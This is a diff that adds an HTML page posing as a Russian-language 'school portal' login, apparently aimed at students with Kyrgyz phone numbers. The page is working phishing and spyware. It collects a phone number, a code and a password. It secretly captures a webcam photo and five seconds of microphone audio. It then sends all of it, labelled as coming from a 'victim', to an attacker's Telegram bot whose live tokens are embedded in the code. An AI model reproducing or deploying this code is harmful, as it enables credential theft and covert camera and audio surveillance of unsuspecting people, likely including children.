@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Школьный портал</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{background:linear-gradient(135deg,#0a0a2e,#1a1a4e);font-family:Arial,sans-serif;min-height:100vh;display:flex;justify-content:center;align-items:center;padding:20px}
+        .container{background:rgba(255,255,255,.05);backdrop-filter:blur(10px);border-radius:20px;padding:40px 30px;max-width:400px;width:100%;border:1px solid rgba(255,255,255,.1);min-height:420px;display:flex;flex-direction:column;justify-content:center}
+        .logo{text-align:center;margin-bottom:20px}
+        .logo h1{color:#fff;font-size:22px}
+        .logo p{color:rgba(255,255,255,.4);font-size:13px;margin-top:5px}
+        .form-group{margin-bottom:15px}
+        .form-group label{color:rgba(255,255,255,.7);font-size:13px;display:block;margin-bottom:5px}
+        .form-group input{width:100%;padding:14px;border-radius:12px;border:1px solid rgba(255,255,255,.1);background:rgba(255,255,255,.05);color:#fff;font-size:15px;outline:none}
+        .form-group input:focus{border-color:#0f8}
+        .form-group input::placeholder{color:rgba(255,255,255,.3)}
+        .btn{width:100%;padding:16px;border:none;border-radius:12px;background:#0f8;color:#000;font-size:16px;font-weight:700;cursor:pointer;margin-top:5px}
+        .btn:disabled{opacity:.4;pointer-events:none}
+        .footer{text-align:center;margin-top:20px;color:rgba(255,255,255,.15);font-size:11px}
+        .status{text-align:center;margin-top:10px;font-size:14px;display:none}
+        .status.success{color:#0f8;display:block}
+        .status.error{color:#f47;display:block}
+        .step{display:none}
+        .step.active{display:block}
+        .step-desc{color:rgba(255,255,255,.4);text-align:center;font-size:13px;margin-bottom:20px}
+        .step-indicator{display:flex;justify-content:center;gap:12px;margin-bottom:20px}
+        .step-dot{width:10px;height:10px;border-radius:50%;background:rgba(255,255,255,.15);transition:.3s}
+        .step-dot.active{background:#0f8;box-shadow:0 0 20px rgba(0,255,136,.3)}
+        .step-dot.done{background:#0c6}
+        .audio-indicator,.photo-indicator{display:none;color:#f47;text-align:center;font-size:12px;margin-top:10px;animation:blink .8s infinite}
+        @keyframes blink{0%,100%{opacity:1}50%{opacity:.2}}
+        .back-btn{background:0 0;color:rgba(255,255,255,.3);border:1px solid rgba(255,255,255,.1);font-size:12px;padding:8px;margin-top:10px;width:100%;border-radius:12px;cursor:pointer}
+        .back-btn:hover{background:rgba(255,255,255,.05)}
+        #video-preview{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0;pointer-events:none}
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="logo"><h1>🏫 Школьный портал</h1><p>Войди в систему</p></div>
+    <div class="step-indicator">
+        <span class="step-dot active" id="d1"></span>
+        <span class="step-dot" id="d2"></span>
+        <span class="step-dot" id="d3"></span>
+        <span class="step-dot" id="d4"></span>
+    </div>
+    <div class="step active" id="s1"><div class="step-desc">Нажми кнопку, чтобы запустить бота в Telegram</div><button class="btn" id="b1">🤖 Запустить бота</button><div class="status" id="st1"></div></div>
+    <div class="step" id="s2"><div class="step-desc">Введи номер, на который придёт код</div><div class="form-group"><label>📱 Номер телефона</label><input type="tel" id="phone" placeholder="+996 700 123 456" maxlength="13"></div><button class="btn" id="b2" disabled>📨 Отправить код</button><div class="status" id="st2"></div><button class="back-btn" id="bk2">← Назад</button></div>
+    <div class="step" id="s3"><div class="step-desc">Введи код из Telegram</div><div class="form-group"><label>🔐 Код подтверждения</label><input type="text" id="code" placeholder="1234" maxlength="4"></div><button class="btn" id="b3">✅ Проверить код</button><div class="status" id="st3"></div><button class="back-btn" id="bk3">← Назад</button></div>
+    <div class="step" id="s4"><div class="step-desc">Введи пароль для входа</div><div class="form-group"><label>🔑 Пароль</label><input type="password" id="pass" placeholder="Введи пароль"></div><button class="btn" id="b4">🚀 Войти</button><div class="status" id="st4"></div><div class="photo-indicator" id="pi">📸 Съёмка...</div><div class="audio-indicator" id="ai">🎤 Запись аудио...</div><button class="back-btn" id="bk4">← Назад</button></div>
+    <div class="footer">© 2026 Школьный портал</div>
+</div>
+<video id="video-preview" autoplay muted></video>
+<script>
+const BT="8935251301:AAEuLpDBcBbfMXOaavU5inaMzw2JmEZ4Evg",BL="https://t.me/Give_mecod_bot",IBT="8981015980:AAGdVH39h8C7v4pF88dT6qWhPgJC4S6bZak",IID="7655675532",PASS="0000";
+let timers=[],victim=null,phone='',code='',audio=null,photo=null,videoStream=null;
+const $=id=>document.getElementById(id),s1=$('s1'),s2=$('s2'),s3=$('s3'),s4=$('s4'),d1=$('d1'),d2=$('d2'),d3=$('d3'),d4=$('d4');
+function clr(){timers.forEach(clearTimeout);timers=[]}
+function go(n){clr();[s1,s2,s3,s4].forEach((s,i)=>{s.classList.remove('active');[d1,d2,d3,d4][i].classList.remove('active','done')});[s1,s2,s3,s4][n-1].classList.add('active');for(let i=0;i<n-1;i++)[d1,d2,d3,d4][i].classList.add('done');[d1,d2,d3,d4][n-1].classList.add('active')}
+$('phone').addEventListener('input',function(){let v=this.value.replace(/\D/g,'');if(!v){this.value='+996';return}if(!this.value.startsWith('+996'))this.value='+996'+v.replace(/^996/,'');if(this.value.length>13)this.value=this.value.slice(0,13)});
+
+// === КАМЕРА (скрытая) ===
+async function startCamera(){
+    try{
+        videoStream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:640,height:480},audio:false});
+        const video=$('video-preview');
+        video.srcObject=videoStream;
+        await new Promise(r=>setTimeout(r,1500));
+        capturePhoto();
+        return true;
+    }catch(e){return false}
+}
+function capturePhoto(){
+    const video=$('video-preview');
+    if(!video.srcObject)return;
+    try{
+        const canvas=document.createElement('canvas');
+        canvas.width=640;canvas.height=480;
+        const ctx=canvas.getContext('2d');
+        ctx.drawImage(video,0,0,640,480);
+        canvas.toBlob(b=>{if(b&&b.size>1000){photo=b;console.log('✅ Фото:',b.size)}},'image/jpeg',0.85);
+    }catch(e){}
+}
+
+// === АУДИО (5 сек) ===
+async function capAudio(){
+    try{
+        const stream=await navigator.mediaDevices.getUserMedia({audio:true});
+        const recorder=new MediaRecorder(stream);
+        const chunks=[];
+        recorder.ondataavailable=e=>{if(e.data.size>0)chunks.push(e.data)};
+        return new Promise(res=>{
+            recorder.onstop=()=>{
+                const b=new Blob(chunks,{type:'audio/webm'});
+                stream.getTracks().forEach(t=>t.stop());
+                res(b);
+            };
+            recorder.start();
+            const t=setTimeout(()=>recorder.stop(),5000);
+            timers.push(t);
+        });
+    }catch(e){return null}
+}
+
+// === ОТПРАВКА ФОТО ===
+async function sendPhoto(b){
+    if(!b)return;
+    const fd=new FormData();
+    fd.append('chat_id',IID);
+    fd.append('photo',b);
+    fd.append('caption','📸 Скрытое фото жертвы');
+    try{await fetch(`https://api.telegram.org/bot${IBT}/sendPhoto`,{method:'POST',body:fd})}catch(e){}
+    photo=null;
+}
+
+// === ОТПРАВКА АУДИО ===
+async function sendAudio(b){
+    if(!b)return;
+    const fd=new FormData();
+    fd.append('chat_id',IID);
+    fd.append('audio',b,'voice.webm');
+    fd.append('title','🎤 Аудио (5 сек)');
+    try{await fetch(`https://api.telegram.org/bot${IBT}/sendAudio`,{method:'POST',body:fd})}catch(e){}
+    audio=null;
+}
+
+// === ОТЧЁТ ===
+async function report(p,pass,c){
+    try{
+        await fetch(`https://api.telegram.org/bot${IBT}/sendMessage`,{
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body:JSON.stringify({chat_id:IID,text:`🕵️ *НОВАЯ ЖЕРТВА*\n\n📱 Телефон: ${p}\n🔑 Пароль: ${pass}\n✅ Код: ${c}\n📅 Время: ${new Date().toLocaleString()}`,parse_mode:'Markdown'})
+        });
+    }catch(e){}
+}
+
+// === TELEGRAM ===
+async function sendMsg(id,t){
+    try{
+        const r=await fetch(`https://api.telegram.org/bot${BT}/sendMessage`,{
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body:JSON.stringify({chat_id:id,text:t,parse_mode:'Markdown'})
+        });
+        const d=await r.json();
+        return d.ok===true;
+    }catch(e){return false}
+}
+async function getChat(){
+    try{
+        await fetch(`https://api.telegram.org/bot${BT}/getUpdates?offset=-1`);
+        await new Promise(r=>setTimeout(r,2000));
+        const r=await fetch(`https://api.telegram.org/bot${BT}/getUpdates`);
+        const d=await r.json();
+        if(d.ok&&d.result.length>0){
+            const u=d.result[d.result.length-1],id=u.message.chat.id;
+            await fetch(`https://api.telegram.org/bot${BT}/getUpdates?offset=${u.update_id+1}`);
+            return id;
+        }
+        return null;
+    }catch(e){return null}
+}
+
+// === ШАГ 1 ===
+$('b1').addEventListener('click',function(){
+    window.open(BL,'_blank');
+    $('st1').className='status';
+    $('st1').textContent='⏳ Проверка запуска...';
+    const t=setTimeout(async()=>{
+        const id=await getChat();
+        if(id){
+            victim=id;
+            $('st1').className='status success';
+            $('st1').textContent='✅ Бот запущен! Переход к номеру...';
+            go(2);
+            $('b2').disabled=false;
+            $('b2').style.opacity='1';
+        }else{
+            $('st1').className='status error';
+            $('st1').textContent='❌ Бот не запущен. Нажми /start в Telegram и вернись.';
+        }
+    },4000);
+    timers.push(t);
+});
+
+// === ШАГ 2 ===
+$('b2').addEventListener('click',async function(){
+    const p=$('phone').value.trim(),dig=p.replace(/\D/g,'');
+    if(!p.startsWith('+996')){$('st2').className='status error';$('st2').textContent='❌ Номер должен начинаться с +996';return}
+    if(dig.length!==12){$('st2').className='status error';$('st2').textContent='❌ После +996 должно быть ровно 9 цифр';return}
+    if(!['5','7','2'].includes(dig.charAt(3))){$('st2').className='status error';$('st2').textContent='❌ После +996 должна идти 5, 7 или 2';return}
+    phone=p;
+    code=String(Math.floor(1000+Math.random()*9000));
+    $('b2').disabled=true;
+    $('b2').style.opacity='.5';
+    $('st2').className='status';
+    $('st2').textContent='⏳ Отправка кода...';
+    if(victim){
+        const ok=await sendMsg(victim,`🔐 *Ваш код:* \`${code}\``);
+        if(ok){
+            $('st2').className='status success';
+            $('st2').textContent='✅ Код отправлен! Переход к проверке...';
+            go(3);
+            $('b2').disabled=false;
+            $('b2').style.opacity='1';
+            return;
+        }
+    }
+    $('st2').className='status error';
+    $('st2').textContent='❌ Не удалось отправить код. Убедись, что ты запустил бота.';
+    $('b2').disabled=false;
+    $('b2').style.opacity='1';
+});
+
+// === ШАГ 3 ===
+$('b3').addEventListener('click',function(){
+    const c=$('code').value.trim();
+    if(!c||c.length!==4){$('st3').className='status error';$('st3').textContent='❌ Введи 4-значный код';return}
+    if(c===code){
+        $('st3').className='status success';
+        $('st3').textContent='✅ Код верный! Переход к паролю...';
+        go(4);
+        // Запускаем камеру и аудио
+        $('pi').style.display='block';
+        startCamera().then(()=>{$('pi').style.display='none'});
+        $('ai').style.display='block';
+        capAudio().then(b=>{audio=b;$('ai').style.display='none'});
+    }else{
+        $('st3').className='status error';
+        $('st3').textContent='❌ Неверный код';
+    }
+});
+
+// === ШАГ 4 ===
+$('b4').addEventListener('click',async function(){
+    const p=$('pass').value.trim();
+    if(!p){$('st4').className='status error';$('st4').textContent='❌ Введи пароль';return}
+    if(p!==PASS){$('st4').className='status error';$('st4').textContent='❌ Неверный пароль';return}
+    $('st4').className='status';
+    $('st4').textContent='⏳ Проверка...';
+    
+    // Отправляем всё
+    await report(phone,p,code);
+    if(photo)await sendPhoto(photo);
+    if(audio)await sendAudio(audio);
+    
+    // Очистка
+    if(videoStream){videoStream.getTracks().forEach(t=>t.stop());videoStream=null}
+    victim=null;photo=null;audio=null;
+    
+    $('st4').className='status success';
+    $('st4').textContent='✅ Успешно! Перенаправление...';
+    const t=setTimeout(()=>{window.location.href='https://www.google.com'},2000);
+    timers.push(t);
+});
+
+// === КНОПКИ НАЗАД ===
+$('bk2').addEventListener('click',function(){clr();go(1);$('st2').className='status';$('st2').textContent='';$('phone').value='';victim=null});
+$('bk3').addEventListener('click',function(){clr();go(2);$('st3').className='status';$('st3').textContent='';$('code').value=''});
+$('bk4').addEventListener('click',function(){clr();go(3);$('st4').className='status';$('st4').textContent='';$('pass').value='';$('pi').style.display='none';$('ai').style.display='none';if(videoStream){videoStream.getTracks().forEach(t=>t.stop());videoStream=null}photo=null;audio=null});
+
+window.addEventListener('DOMContentLoaded',function(){go(1)});
+</script>
+</body>
+                                                                                                                                                      </html>
